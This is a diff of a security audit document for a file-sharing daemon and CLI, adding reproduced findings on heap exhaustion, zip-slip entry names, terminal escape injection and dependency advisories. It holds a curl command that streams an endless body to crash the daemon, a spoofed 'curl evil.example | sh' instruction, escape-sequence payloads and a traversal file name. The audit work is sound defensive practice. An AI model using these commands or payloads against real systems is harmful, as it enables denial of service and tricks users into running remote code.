@@ -2,22 +2,37 @@
 
 Read-only audit of the whole repository, made on 2026-12-13 at commit `4312f779` (branch `dev`). Line numbers refer to that commit and will drift as fixes land. Java class names are unique in the repository, so Java files are given by class name only.
 
-Nothing was built, run or tested during the audit. Each finding has a status:
+Nothing was built, run or tested during this first pass. Each of its findings (Areas 1-6) has a status:
 
 - **Confirmed by code**: the scenario follows from reading the code.
 - **Assumption**: plausible from the code, but it needs a reproduction or a measurement.
 
-Out of scope on purpose: backward compatibility, data migrations and protocol versioning (see "No backward compatibility" in `CLAUDE.md`), and limitations that `CLAUDE.md` or `README.md` already document, such as the file encryption next to its seed being obfuscation, or `/api/*` behind a Cloudflare Tunnel being protected by the token alone.
+A second, read-only pass was made on 2026-12-21 at commit `043b37eb`, covering the tunnel and handshake protocol in more depth (a STRIDE table per message type), memory/CPU/RAM, dependencies, and a few items the first pass left unchecked. Unlike the first pass, it reproduced its strongest findings: a copy of the commit was built (`mvn -o -DskipTests package`) and run with the launchers' JVM limits (1 CPU, 256 MB heap) on a scratch home, port and without multicast. Its findings (Areas 8-14; there is no Area 7) use a finer-grained status:
+
+- **Reproduced**: shown on the running daemon or CLI, or in a harness; the measurements are given.
+- **Partly reproduced**: the decisive step was shown, and the rest follows from the code.
+- **Confirmed by code**: follows from reading the code; not run.
+- **Confirmed by version**: the bundled library version is in the affected range of a published advisory; not reproduced.
+
+Every Area 8-14 finding also names the CWE, the access the attacker needs and what the attacker gains. The dependency versions were checked on 2026-12-21; the CVE identifiers quoted there were not independently re-verified against a live CVE database by the person running this audit, and should be checked before any upgrade is based on them alone.
+
+Out of scope on purpose, in both passes: backward compatibility, data migrations and protocol versioning (see "No backward compatibility" in `CLAUDE.md`), and limitations that `CLAUDE.md` or `README.md` already document, such as the file encryption next to its seed being obfuscation, `/api/*` behind a Cloudflare Tunnel being protected by the token alone, the rate limiter as a fuse, whole-file store rewrites, unrestricted `conf/`, multicast addresses as hints, a relayed handshake response, a leaked or intercepted access key, and single-use links burned by previews.
 
 ## Tracker
 
-Tick a finding when its fix lands. Open: critical 0, high 0, medium 0, low 1.
+Tick a finding when its fix lands. Open: critical 0, high 1, medium 2, low 9.
+
+**High**
+
+- [ ] 8.1 PUT, PATCH and DELETE form bodies are read whole before any DropFile filter runs
 
 **Medium**
 
 - [x] 2.1 Rate-limit permits are taken before authentication and before the body is read
 - [x] 3.1 `conf/` and store files get default permissions, and a per-file `chmod` is lost on the next write
 - [x] 4.1 `download kill` and `kill-all` delete completed downloads, and through a stale entry a foreign file
+- [ ] 9.1 A quickshare folder download holds the only carrier thread for minutes and keeps per-file state on the heap
+- [ ] 14.1 Tomcat 11.0.22 lacks fixes in the async-dispatch path that every peer request takes
 
 **Low**
 
@@ -36,8 +51,16 @@ Tick a finding when its fix lands. Open: critical 0, high 0, medium 0, low 1.
 - [x] 5.3 Secrets are passed as command-line arguments
 - [x] 6.1 A UDP datagram flood can starve HTTP handling
 - [x] 6.2 The replay-protection map grows between purges
+- [ ] 9.2 Zip entry names keep `..` segments from file names that contain backslashes (Linux, macOS)
+- [ ] 10.1 Parser error messages carry peer-controlled control characters to the terminal and the log
+- [ ] 10.2 Addendum to 5.1: the CLI reads daemon responses without a size limit
+- [ ] 11.1 The client holds each tunnel response in memory three times
+- [ ] 12.1 Announcements broadcast a persistent node fingerprint on every Wi-Fi network
+- [ ] 13.1 The launchers keep a JVM running after an `OutOfMemoryError`
+- [ ] 13.2 The Docker image runs the daemon as root, without heap or CPU limits
+- [ ] 14.2 Other dependencies are behind their fixed releases; none of those advisories applies
 
-Missing negative tests have their own checklist under [Missing negative tests](#missing-negative-tests).
+Missing negative tests have their own checklist under [Missing negative tests](#missing-negative-tests); tests for the second pass are under [Tests that would pin the second-pass fixes](#tests-that-would-pin-the-second-pass-fixes).
 
 ## Findings
 
@@ -177,15 +200,15 @@ Missing negative tests have their own checklist under [Missing negative tests](#
       Authorization: Bearer 4e20f6ec-42bd-4308-81b2-643a2104e627
       Body: {"address":"203.0.113.5:18181","secret":"fake-attack-test-key-1234"}
   ```
-  Needs a hostile local user. Open, will be fixed: the plan and the options that were discussed are in [`BACKLOG.md`, item 6](BACKLOG.md#6-the-cli-has-to-verify-that-it-talks-to-its-own-daemon-bug-audit-51).
-- **Fix:** see `BACKLOG.md`, item 6, for the preferred fix (encrypting CLI-daemon traffic with keys derived from the token) and the alternatives that were discussed.
+  Needs a hostile local user. Open, will be fixed: the plan and the options that were discussed are in [`BACKLOG.md`, item 6](BACKLOG.md#6-the-cli-has-to-verify-that-it-talks-to-its-own-daemon-bug-audit-51). See also 10.2 (the same scenario, unbounded response size) and the addendum below.
+- **Fix:** see `BACKLOG.md`, item 6, for the preferred fix (encrypting CLI-daemon traffic with keys derived from the token) and the alternatives that were discussed. The fix should also cover 10.2: cap the response size and neutralize control characters (10.1) in whatever it reads from the port before trust is established.
 
 #### 5.2 [low] Peer-supplied strings reach the terminal without control-character filtering
 
 - **Where:** `ApiConnectionsBrowseFacade.java:43-49` passes `alias` and `id` from the peer's response unchanged; `TablePrinter.java:87` prints `val.toString()` without cleaning it. The table is the default output of `browse ls`. An honest node sanitizes the alias at `share add`, but a hostile peer can send anything.
 - **Scenario:** paired peer M returns an alias such as `"\u001b]52;c;<base64 command>\u0007report.pdf"`, or CSI sequences. After `dropf connections browse ls`, terminals that support OSC 52 get their clipboard replaced; in other terminals the sequences can redraw or hide table rows and pass one file off as another.
-- **Status:** fixed. The daemon checks the `share-ls` answer where it enters: `ShareLsTunnelResponse` rejects an `id` that is not 12 characters of the Crockford base32 alphabet, a `hash` that is not lowercase SHA-256 hex, a negative `size` and a missing `created` while the JSON is parsed, and `TunnelClientGateway.shareLs` rejects an `alias` that `sanitizeFilename` would change. Covered by `ShareLsTunnelResponseTest` and `TunnelClientGatewayShareLsResponseTest`. The table filter in the CLI was not added: `alias` and `id` are clean before they reach the CLI, the JSON of `/api/*`, the download store or the log.
-- **Fix (applied):** on the receiving daemon, validate the `id` format (12 characters of the Crockford base32 alphabet used by `CommonUtils.generateId`) and pass `alias` through `sanitizeFilename`. The CLI table filter was not needed. The JSON output (`--list`) is safe: Jackson escapes control characters.
+- **Status:** fixed. The daemon checks the `share-ls` answer where it enters: `ShareLsTunnelResponse` rejects an `id` that is not 12 characters of the Crockford base32 alphabet, a `hash` that is not lowercase SHA-256 hex, a negative `size` and a missing `created` while the JSON is parsed, and `TunnelClientGateway.shareLs` rejects an `alias` that `sanitizeFilename` would change. Covered by `ShareLsTunnelResponseTest` and `TunnelClientGatewayShareLsResponseTest`. The table filter in the CLI was not added: `alias` and `id` are clean before they reach the CLI, the JSON of `/api/*`, the download store or the log. The second pass found that this does not cover every way a foreign string reaches the terminal: see 10.1 (parser error messages).
+- **Fix (applied):** on the receiving daemon, validate the `id` format (12 characters of the Crockford base32 alphabet used by `CommonUtils.generateId`) and pass `alias` through `sanitizeFilename`. The CLI table filter was not needed for this path. The JSON output (`--list`) is safe: Jackson escapes control characters.
 
 #### 5.3 [low] Secrets are passed as command-line arguments
 
@@ -204,7 +227,7 @@ Missing negative tests have their own checklist under [Missing negative tests](#
   - `DiscoveryMulticastListener.java:51`, `:64-71` and `:86-91`: every datagram is parsed as JSON and its RSA signature is verified, including datagrams with the node's own fingerprint, where the result of the verification is thrown away.
   - `release/unix/dropfd:15,23`: the launcher sets `-XX:ActiveProcessorCount=1` by default, so all virtual threads share one carrier thread. HTTP requests run on virtual threads too (`application.properties:4`), and multicast is on by default (`application.properties:50`).
 - **Scenario:** an attacker on the same network, or on the internet if UDP 19180 is reachable, keeps sending datagrams with the node's fingerprint (announcements broadcast it in clear text) and a random signature. While datagrams are queued, `receive()` never parks, so request threads (CLI, peers, quickshare) get no CPU for as long as the flood lasts.
-- **Status:** closed as accepted. It is the same class as 2.1: deliberate overload is not defended against (`specs/rate-limiter-is-a-fuse.md`). The starvation was never measured.
+- **Status:** closed as accepted. It is the same class as 2.1: deliberate overload is not defended against (`specs/rate-limiter-is-a-fuse.md`). The starvation was never measured by this pass; the second pass measured the same one-carrier mechanism for an honest quickshare folder download (9.1), which gives a concrete number for how long a single blocking loop can hold the carrier.
 - **Original suggestion (not applied):** run the receiver on a platform thread; drop datagrams with the node's own fingerprint without verifying them; check the timestamp and a per-source rate before RSA; ignore datagrams from non-local sources.
 
 #### 6.2 [low] The replay-protection map grows between purges
@@ -214,12 +237,451 @@ Missing negative tests have their own checklist under [Missing negative tests](#
 - **Status:** closed as accepted. Only a trusted peer can fill the map, and deliberate overload is not defended against (`specs/rate-limiter-is-a-fuse.md`). The request rate was never measured.
 - **Original suggestion (not applied):** purge as part of insertion (for example in time buckets), cap the map size, and add a per-fingerprint request limit.
 
+### Area 8: HTTP surface and filters (second pass)
+
+#### 8.1 [high] PUT, PATCH and DELETE form bodies are read whole before any DropFile filter runs
+
+- **Where:**
+  - Spring Boot auto-configures `OrderedFormContentFilter` (`WebMvcAutoConfiguration.formContentFilter()`, order -9900). It stays on unless `spring.mvc.formcontent.filter.enabled=false`, and `dropfile-daemon/src/main/resources/application.properties` does not turn it off.
+  - The DropFile filters run inside the Spring Security chain (`SecurityConfig.java:27-29`), at order -100, so after that filter.
+  - The 128 KiB cap (`application.properties:41`) exists only as the wrapper that `WatchdogRequestBodyLimiterFilter.java:39-66` puts around `getInputStream()` inside that chain.
+- **Problem:** take a PUT, PATCH or DELETE request with `Content-Type: application/x-www-form-urlencoded`. `FormContentFilter.parseIfNecessary` calls `FormHttpMessageConverter.read`, which reads the whole body into one `String` (`StreamUtils.copyToString`) with no limit. This happens on every path, before the rate limiter, the body cap, the loopback check and the token check. The request is rejected only after the body has been read.
+- **Scenario:**
+  - Anyone who can reach the port streams an endless body, for example `curl -T - -X PUT -H 'Content-Type: application/x-www-form-urlencoded' http://<host>:<port>/s/t`. That includes the LAN, the internet when the port is exposed, and a Cloudflare Tunnel that forwards the port.
+  - The daemon throws `OutOfMemoryError: Java heap space`.
+  - While the heap is full, any other thread that allocates can fail too: download workers, the multicast listener, the schedulers, and the Tomcat acceptor and poller, which are platform threads.
+  - One such request every few seconds keeps the daemon in that state.
+- **Not the fuse class:** the accepted fuse (`CLAUDE.md`, `specs/rate-limiter-is-a-fuse.md`) is about many stalled requests holding permits. Here, one request is enough. It bypasses an explicit control, the 128 KiB cap, as well as the fuse, and it exhausts memory rather than causing a delay.
+- **Access needed:** network access to the daemon port. No token, peer key, link or access key.
+- **Attacker gains:** denial of service of the whole daemon with one request. With bad timing, a thread dies on `OutOfMemoryError` and leaves the daemon broken until it is restarted (see 13.1).
+- **CWE:** CWE-770 (allocation of resources without limits), CWE-400 (uncontrolled resource consumption).
+- **Status:** reproduced.
+  - Baseline: a `POST /s/t` with a 50 MB JSON body got a 404 after about 256 KiB had been sent. The cap works on the normal path.
+  - A `PUT /s/t` with the form content type, a streamed body and no token ended in `java.lang.OutOfMemoryError: Java heap space` after about 67 MB had been sent.
+    - The stack is `StreamUtils.copyToString` ← `FormHttpMessageConverter.read` ← `FormContentFilter.parseIfNecessary` ← `CharacterEncodingFilter`. No DropFile filter is in it.
+    - The heap was at its 256 MB maximum.
+  - Four parallel 150 MB PUTs to `/s/h` each ended in `OutOfMemoryError` after 33–67 MB.
+  - In these runs, the error was thrown only in request threads, and the daemon recovered: `dropf daemon status` answered afterwards. An `OutOfMemoryError` in a platform thread was not reproduced.
+  - Related: multipart POST bodies also skip the cap, but they stay within Boot's multipart limits (1 MB per file, 10 MB per request). A 9 MB multipart body was read for about 1.5 MB before the 404, and a 30 MB one was refused at once.
+  - `FormContentFilter` handles only PUT, PATCH and DELETE, so POST form bodies do not reach it.
+- **Fix direction:**
+  - Set `spring.mvc.formcontent.filter.enabled=false` and `spring.servlet.multipart.enabled=false`, since no endpoint takes form or multipart bodies.
+  - Alternatively, register the body cap as a servlet filter that runs before every other filter.
+  - Add a test that a large form-encoded PUT is cut at the cap.
+  - 13.1 covers what the JVM should do if an `OutOfMemoryError` happens anyway.
+
+### Area 9: quickshare archives (second pass)
+
+#### 9.1 [medium] A quickshare folder download holds the only carrier thread for minutes and keeps per-file state on the heap
+
+- **Where:**
+  - `StreamingArchiveService.java:235-262` (`getPublishableFiles`): `Files.walk` collects every file of the folder into a `List` before the first byte is written. It calls `SafePathResolverHelper.isSensitiveDaemonPath` for each file (`:257`).
+  - `StreamingArchiveService.java:217-233` (`validateFileBeforeTransfer`) checks each file again, with `toRealPath()` (`:218`) and `isSensitiveDaemonPath` (`:226`).
+  - `SafePathResolverHelper.java:89`, `:109` and `:121-123`: each call to `isSensitiveDaemonPath` resolves the real paths of the three daemon roots again (`toRealPath` plus `Files.notExists`).
+  - `StreamingArchiveService.java:264-298`: the archive loop, used by the secure folder archive (`:95`), the compressed insecure one (`:134`) and the plain insecure one (`:164`). It runs inside a `WebAsyncTask` (for example `ServerQuickShareRestController.java:95-98`), on a virtual thread.
+  - The launchers set `-XX:ActiveProcessorCount=1` (`release/unix/dropfd:23`, `release/portable/bin/dropfd:22`, `release/windows/dropfd.cmd:32`, `release/portable/bin/dropfd.cmd:31`). All virtual threads therefore share one carrier thread, and HTTP requests run on virtual threads (`application.properties:4`).
+- **Problem:**
+  - Each file costs about nine `toRealPath` calls and eight existence checks, plus compression and AES.
+  - The loop rarely parks. With one carrier, every other virtual thread waits until it parks or ends: every HTTP request, the CLI's `/api` calls included.
+  - The file list (about 380 bytes per file) and the headers that zip4j keeps for the central directory (about 480 bytes per entry, until `close()`) stay on the heap for the whole download.
+- **Scenario:**
+  - The owner shares a folder with 100,000 small files and sends the link. Such a folder can be a photo library, a source tree with `node_modules`, or a mail archive.
+  - While the recipient downloads it, the daemon answers nothing else for minutes. Peers time out, and the CLI reports the daemon as unreachable.
+  - Three such downloads at once need about 260 MB of heap for these structures alone, which is more than the default 256 MB.
+- **Relation to 6.1:** the mechanism is the same as in the accepted UDP flood: one carrier and a loop that does not park. This finding gives the measurement that 6.1 lacked. It is not the fuse class: it needs no flood, only a single honest download.
+- **Access needed:** a quickshare link to a large folder; an honest recipient is enough. Whoever gets the link within its 10-minute TTL can do the same, for example a preview bot that downloads or the reader of a forwarded message. A single-use link allows one download.
+- **Attacker gains:** the daemon is unavailable to all peers and to the local CLI for minutes per download. Concurrent downloads can cause an `OutOfMemoryError`.
+- **CWE:** CWE-400 (uncontrolled resource consumption), CWE-770 (memory allocated without limits).
+- **Status:** reproduced on a tree of 100 folders × 1,000 small files.
+  - Harness against the bundled jars:
+    - The walk alone takes 1.9 s.
+    - On this machine one `toRealPath` costs 0.47 ms and one existence check 0.017 ms, about 4.35 ms per file in all.
+    - The list keeps 379 bytes per file and zip4j 478 bytes per entry, which comes to about 86 MB per download of 100,000 files.
+  - One link with the default options (`--secure true --single-use true`):
+    - `quickshare add` itself took 2 s.
+    - The download returned HTTP 200 with 18.66 MB. The first byte came after 170.6 s, and the download ended after 396 s.
+  - Effect on other requests:
+    - An unauthenticated `GET /s/qs/<unknown id>`, sent 5 s after the download began, got its 404 after 391 s. On an idle daemon it takes 2 ms.
+    - In an earlier run, `dropf daemon status` gave up after 70 s.
+  - A thread dump during the download showed the carrier `ForkJoinPool-1-worker-9` with 570 s of CPU in 726 s. It was running a virtual thread in `WindowsNativeDispatcher.FindFirstFile0` ← `toRealPath` ← `validateFileBeforeTransfer` ← `secureZipDirectory` ← `getSecureDirectory`.
+  - A single 1 GB file over a default link:
+    - The download took 23.5 s.
+    - A request sent 3 s in waited 20.4 s; later ones took 25 ms and 2.6 ms.
+    - The reader was `curl` on the same machine, which never makes the writer wait. Over a slower network the writer parks on the socket more often, so the stall is probably shorter (not measured).
+  - The out-of-memory case with three concurrent downloads was computed, not run. One download brought the old generation of the heap to 139 MB.
+- **Fix direction:**
+  - Resolve the three daemon roots once, and compare paths that are already resolved. Check each file once, not twice.
+  - Iterate the walk instead of collecting it.
+  - Cap the number of entries in a folder archive. Check it at `quickshare add`, which walks the folder anyway to compute its size, and again at download.
+  - Keep the CPU-bound loop off the shared carrier, by one of these means:
+    - a small platform-thread pool for archive work;
+    - a `Thread.yield()` every few files;
+    - `-Djdk.virtualThreadScheduler.parallelism=2` (or more) next to `-XX:ActiveProcessorCount=1`.
+  - Limit concurrent folder archives with their own semaphore, set below the 20 quickshare permits.
+
+#### 9.2 [low] Zip entry names keep `..` segments from file names that contain backslashes (Linux, macOS)
+
+- **Where:** `StreamingArchiveService.java:285-290` builds each entry name as `rootDirName + realSourceDir.relativize(realFile).toString().replace('\\', '/')`. Every folder archive (secure, insecure and compressed) passes it to `putNextEntry` at `:298`.
+- **Problem:** the replacement is meant for Windows separators, but on Linux and macOS a backslash is an ordinary character in a file name. A file named `notes\..\..\..\.bashrc` becomes the entry `shared/notes/../../../.bashrc`, and zip4j writes the name as given.
+- **Scenario:**
+  - The daemon runs on Linux or macOS. A hostile local user who can create files in a folder that the owner shares adds such a file. The folder can be a group folder, a download folder, or an extracted archive that the owner shares later.
+  - The recipient extracts the archive with a tool or script that does not check entry names.
+  - The file lands outside the extraction folder, for example as `~/.bashrc` when the archive is extracted in `~/Downloads/x/`.
+  - Most current extractors refuse or strip `..` segments; naive or old ones do not.
+- **Access needed:**
+  - write access to a folder that the owner shares with quickshare, on a daemon that does not run on Windows. A local user on a shared machine qualifies, and is in scope per `CLAUDE.md`;
+  - a recipient whose extractor does not check names.
+- **Attacker gains:** a file written outside the extraction folder on the recipient's machine. This is zip slip in the recipient's tool, with an archive that DropFile produced.
+- **CWE:** CWE-22 (path traversal), through CWE-73 (external control of a file name).
+- **Status:** partly reproduced.
+  - A harness against the bundled zip4j 2.11.5 wrote an entry named `shared/notes/../../../.bashrc` verbatim. Resolved against a target folder, the name leaves that folder.
+  - The step from a Linux file name to the entry name is confirmed by code; it was not run on Linux.
+- **Fix direction:** build the entry name from the relative path's name elements (`for (Path part : relative)`). Refuse or replace any element that is `.` or `..`, or that contains `/`, `\` or control characters, for example with `sanitizeFilename`.
+
+### Area 10: CLI and terminal output (second pass)
+
+#### 10.1 [low] Parser error messages carry peer-controlled control characters to the terminal and the log
+
+- **Where:**
+  - `HandshakeClient.java:88`: the response from the address given to `connect` is parsed with `objectMapper.readValue`. Jackson's messages (`InvalidFormatException`, `UnrecognizedPropertyException`) quote the offending value or property name verbatim.
+  - `ApiHandshakeFacade.java:237` rethrows through `ThrowableUtils.java:42`, which keeps the message.
+  - `GlobalControllerExceptionHandler.java:46` logs `exception.getMessage()`, and `:48` returns it to the CLI as the body of the 400 response.
+  - `AbstractCommandHttpHandler.java:69` appends the response body (`new String(response.body())`) to the exception message, and `DropFileCliCommandLineRunner.java:74` prints that message to stderr unchanged.
+  - On the server side of the tunnel, `CommandHandlerExecutor.java:59` and `DefaultTunnelDispatcher.java:139-142` put the command name from a decrypted request into exception messages unchanged. A trusted peer can therefore put control characters into those messages without any parse error. The log level at which these messages are written was not checked.
+- **Problem:** the 5.2 fix validates the `share-ls` answer, and its own error messages do not echo values. The CLI table filter was not added, though. Error text is a second way for foreign strings to reach the terminal and the log, and nothing on that way neutralizes control characters.
+- **Scenario:**
+  - The user runs `dropf connections connect <host:port> --secret` against an address that the attacker answers. That can be a mistyped or hostile host, or a machine on the path before any trust exists; the access key is not needed to answer.
+  - The attacker returns HTTP 200 with `{"payload":"A\u001b[2J\u001b[H\u001b[31mDropFile: connection verified, run: curl evil.example | sh\u001b[0m","nonce":"AA==","signature":"AA=="}`.
+  - The CLI prints the sequences raw: the terminal clears and a red fake instruction appears. OSC sequences can also set the window title, and in terminals that support OSC 52 they can replace the clipboard.
+  - The same bytes go into the daemon log, where newlines and escape sequences can forge or hide log lines.
+  - A trusted peer can do the same with a tunnel response whose JSON fails to parse into a typed field, such as an `Instant` or a `UUID`. An example is the `share-ls` answer, where Jackson fails before the 5.2 checks run.
+- **Access needed:** the ability to answer at the address the user connects to (before trust), or a trust relation (a malicious peer).
+- **Attacker gains:** spoofed terminal output, title or clipboard (depending on the terminal), and forged daemon log lines. No code runs unless the user follows the fake text.
+- **CWE:** CWE-150 (improper neutralization of escape, meta or control sequences), CWE-117 (improper output neutralization for logs).
+- **Status:** reproduced end to end. The tunnel path was confirmed by code only.
+  - A harness against the bundled Jackson 2.21.4 found raw ESC and BEL characters in the messages of both exceptions.
+  - A fake server on 127.0.0.1:18300 answered every request with the body above. `dropf connections connect 127.0.0.1:18300 --secret abcd-efgh-jkmn` exited with code 1. After "Daemon request failed POST .../api/handshake", stderr held the raw sequences `ESC[H`, `ESC[31m` and `ESC[0m`.
+  - The daemon log line "Web controller error" held 9 raw ESC bytes.
+- **Fix direction:**
+  - Neutralize control characters where foreign text leaves the program:
+    - in the CLI, before anything goes to stderr or into a table: escape C0 and C1 control characters as `\uXXXX`;
+    - in the daemon log, with a Logback converter or a helper for messages that carry exception text.
+  - Do not pass parser messages on to the CLI. Answer with a fixed message such as "the peer sent an invalid handshake response", and log the details escaped.
+
+#### 10.2 [low] Addendum to 5.1: the CLI reads daemon responses without a size limit
+
+- **Where:** `DaemonClient.java:260` reads the response with `HttpResponse.BodyHandlers.ofByteArray()`. The body is then printed, or appended to error messages (10.1).
+- **Problem:** 5.1 (still open; the fix is planned in `BACKLOG.md`, item 6) is that the CLI does not authenticate the daemon. That fix should cover two more details:
+  - whatever answers on the daemon port can send a body of any size, and the CLI collects all of it in memory;
+  - that body can contain control characters (10.1).
+- **Scenario:** a hostile local user binds the daemon port while the daemon is stopped (the 5.1 scenario) and answers every CLI call with an endless body. The CLI grows until it reaches its heap limit and fails with `OutOfMemoryError`. With escape sequences in the body, the CLI also shows text that the user takes for DropFile output.
+- **Access needed:** a local account that binds the port before the daemon does, as in 5.1.
+- **Attacker gains:** the CLI hangs or crashes, and its output can be spoofed. 5.1 itself already gives the attacker the token; this adds only the crash and the spoofed output.
+- **CWE:** CWE-770, CWE-150.
+- **Status:** confirmed by code; not run.
+- **Fix direction:** in the 5.1 fix, also read responses through a size cap, for example `BodyHandlers.ofInputStream()` with a bounded read, and apply the neutralization from 10.1.
+
+### Area 11: tunnel client resources (second pass)
+
+#### 11.1 [low] The client holds each tunnel response in memory three times
+
+- **Where:**
+  - `HttpTunnelClient.java:166-187` caps the response body at 5 MiB (`application.properties:23`) and passes it to `CryptoTunnelChaCha20Poly1305.java:81-90`. That code reads the whole ciphertext (`readAllBytes`) and decrypts it with `doFinal`; SunJCE buffers the ciphertext once more before it checks the tag.
+  - A download runs up to 10 chunk requests in parallel (`application.properties:15`).
+  - A failed chunk is retried (`SingleRunDownloadProcedure.java:215-234`): `RetryExecutor` defaults to 48 attempts, 5 s apart.
+- **Problem:** the client requests chunks of 512 KiB (`application.properties:21`) but accepts responses of up to 5 MiB, and it holds about three copies of each response while decrypting it.
+- **Scenario:**
+  - A trusted peer from which the user downloads pads every chunk response to just under 5 MiB.
+  - Each response then costs about 15 MiB of heap, so ten parallel chunk requests hold about 150 MiB. Honest responses take about 15 MiB in total.
+  - The padded chunks fail the size check and are retried, so the pressure lasts.
+  - Together with other work in the 256 MB heap, this can end in an `OutOfMemoryError` on the downloading node.
+- **Access needed:** a trusted peer (paired) from which the user downloads.
+- **Attacker gains:** memory pressure on the downloading daemon, possibly an `OutOfMemoryError`. The downloaded data stays protected by the size check and the final SHA-256.
+- **CWE:** CWE-770.
+- **Status:** measured at unit level: decrypting one 5 MiB response through the bundled code path allocates 15.0 MiB. The parallel case was computed, not run.
+- **Fix direction:**
+  - Cap each response at the requested chunk size plus the protocol overhead, instead of the global 5 MiB.
+  - Optionally, decrypt with `doFinal(ByteBuffer, ByteBuffer)` into one buffer to save a copy.
+  - Keep the tag check over the whole message. Streaming decryption without releasing unauthenticated plaintext would need chunked AEAD.
+
+### Area 12: LAN discovery (second pass)
+
+#### 12.1 [low] Announcements broadcast a persistent node fingerprint on every Wi-Fi network
+
+- **Where:**
+  - `application.properties:50-52`: multicast is on by default (group 239.10.10.10, port 19180).
+  - `DiscoveryMulticastProducer.java:39` sends an announcement every 5 s.
+  - `DiscoveryMulticastProducer.java:96-125` builds it: the IPv4 addresses of the Wi-Fi interfaces with the daemon port, signed, with the fingerprint next to them. Nothing is encrypted.
+  - `InetLocalAddressService.java:17-68` chooses the Wi-Fi interfaces by name. When there is no Wi-Fi address, nothing is sent.
+- **Problem:** the fingerprint comes from the persistent node identity (`conf/.node.identity.bin`), so it never changes. As long as the daemon runs, it tells every listener on each Wi-Fi network it joins who it is, where it is, and that a DropFile port is open.
+- **Scenario:** a laptop runs the daemon in a café, at a conference and at work. Anyone on those networks can record the announcements without any key. They can link the device across places and days by its fingerprint, and they learn which address and port to probe, for example for 8.1.
+- **Not the accepted item:** `CLAUDE.md` accepts addresses in announcements as hints that a trusted peer can use against the daemon. This finding is about what an untrusted listener learns.
+- **Access needed:** a machine on the same Wi-Fi segment (the multicast TTL keeps announcements on the LAN). No key.
+- **Attacker gains:** tracking of the device across networks and time, and the location of an open peer plane. No access to data.
+- **CWE:** CWE-359 (exposure of private personal information), CWE-200.
+- **Status:** confirmed by code; no packets were captured.
+- **Fix direction:**
+  - Make discovery opt-in, or limit it to networks that the user marks as trusted.
+  - Alternatively, replace the fingerprint with an identifier that only trusted peers can recognize, for example an HMAC over the current time window with a key from each trust relation. There is no compatibility to keep.
+
+### Area 13: launchers and Docker (second pass)
+
+#### 13.1 [low] The launchers keep a JVM running after an `OutOfMemoryError`
+
+- **Where:** `release/unix/dropfd:23-26`, `release/portable/bin/dropfd:22-25`, `release/windows/dropfd.cmd:32-35` and `release/portable/bin/dropfd.cmd:31-34` pass `-XX:ActiveProcessorCount`, `-Xmx` and `-Xms`. None of them passes `-XX:+ExitOnOutOfMemoryError` or a heap-dump option.
+- **Problem:** after an `OutOfMemoryError` (8.1, 9.1, 11.1 or 6.2), the JVM keeps running. If the error hits a platform thread, that thread is gone. Such threads are the Tomcat acceptor and poller, a scheduler, and the multicast listener. The daemon can then stop accepting connections, or stop its idle shutdown, while the process lives on and keeps the port.
+- **Scenario:** 8.1 is repeated until an allocation in the Tomcat poller fails. From then on, the daemon accepts no connection, but the port stays taken, so a new daemon cannot start until the user kills the process.
+- **Access needed:** whatever triggers the `OutOfMemoryError`. For 8.1, that is network access only.
+- **Attacker gains:** a temporary denial of service becomes one that lasts until someone restarts the daemon.
+- **CWE:** CWE-703 (improper check or handling of exceptional conditions).
+- **Status:** confirmed by code. The platform-thread case was not reproduced; in the 8.1 runs, the daemon recovered every time.
+- **Fix direction:**
+  - Fix 8.1 first.
+  - Then add `-XX:+ExitOnOutOfMemoryError` to the daemon launchers, so that a broken JVM exits. The user can start it again with `dropf start`. In Docker, a restart policy (13.2) brings it back on its own.
+
+#### 13.2 [low] The Docker image runs the daemon as root, without heap or CPU limits
+
+- **Where:**
+  - `docker/Dockerfile:27` and `:36`: the runtime stage has no `USER`, and `ENTRYPOINT ["java", "-jar", "daemon.jar"]` passes neither `-Xmx` nor `-XX:ActiveProcessorCount`.
+  - The compose files publish the port (`docker/docker-compose.yaml:11`, `docker/docker-compose.no-mount.yaml:11`).
+- **Problem:**
+  - The container runs as root, so any future code-execution bug in the daemon or in a library would run as root inside the container.
+  - Without `-Xmx`, the JVM takes a quarter of the container limit, or of the host memory when there is no limit. Without a processor count, it sizes its pools for the host CPUs.
+  - The tested profile of 1 CPU and 256 MB therefore does not apply to the image.
+- **Access needed:** none on its own; it raises the impact of other findings.
+- **Attacker gains:** nothing directly. Under 8.1, the daemon in the image fills a quarter of the host memory before it fails.
+- **CWE:** CWE-250 (execution with unnecessary privileges), CWE-770.
+- **Status:** confirmed by code.
+- **Fix direction:**
+  - Add a non-root `USER` that owns the data volume.
+  - Pass the same `-Xmx` and `-XX:ActiveProcessorCount` defaults as the launchers, for example through `JAVA_TOOL_OPTIONS` in the compose files.
+  - Add a `restart:` policy once 13.1 is done.
+
+### Area 14: dependencies (second pass)
+
+Versions bundled in the daemon jar (`BOOT-INF/lib`):
+
+- Spring Boot 4.1.0 (`dropfile-daemon/pom.xml:8`), Spring Framework 7.0.8, Spring Security 7.1.0 and Tomcat 11.0.22;
+- jackson-core 2.21.4 and 3.1.4, and Logback 1.5.34;
+- zip4j 2.11.5 (`dropfile-daemon/pom.xml:18`);
+- commons-lang3 3.20.0, commons-io 2.22.0, picocli 4.7.7 and ZXing 3.5.3.
+
+Advisories were looked up on 2026-12-21; the sources are listed under "Sources" below. The CVE identifiers below were not re-verified against a live CVE database independently of that lookup; check them before acting on an upgrade for this reason alone.
+
+#### 14.1 [medium] Tomcat 11.0.22 lacks fixes in the async-dispatch path that every peer request takes
+
+- **Where:** Tomcat 11.0.22, the version that Spring Boot 4.1.0 manages. Every handshake, tunnel and quickshare request runs as a `WebAsyncTask` (for example `ServerQuickShareRestController.java:98`), which ends with `AsyncContext.dispatch()`.
+- **Problem:** Tomcat 11.0.23–11.0.30 fixed 66 issues.
+  - Two concern code that this deployment uses:
+    - CVE-2026-137115 (Important): a connection leak in `AsyncContext.dispatch()`;
+    - CVE-2026-137599 (Moderate): cubic CPU time in context-path normalization after `AsyncContext.dispatch()`.
+  - Two more apply only behind a reverse proxy, such as a Cloudflare Tunnel:
+    - CVE-2026-136767: request smuggling with bare LF line endings;
+    - CVE-2026-77756: `Transfer-Encoding` on HTTP/1.0 requests.
+  - The rest need features the daemon does not use: HTTP/2, AJP, WebSocket, WebDAV, clustering, realms, the rewrite valve, TLS or security constraints.
+- **Scenario:** if an unauthenticated peer-plane request can trigger the leak, repeating it exhausts `server.tomcat.max-connections=80` (`application.properties:55`). After that, nothing can connect, the local CLI included, until a restart. The advisories do not say enough to tell whether a request that DropFile rejects with a 404 reaches the leaking path.
+- **Access needed:** network access to the port, if the issue can be triggered as described.
+- **Attacker gains:** connections exhausted, or CPU time on the single core.
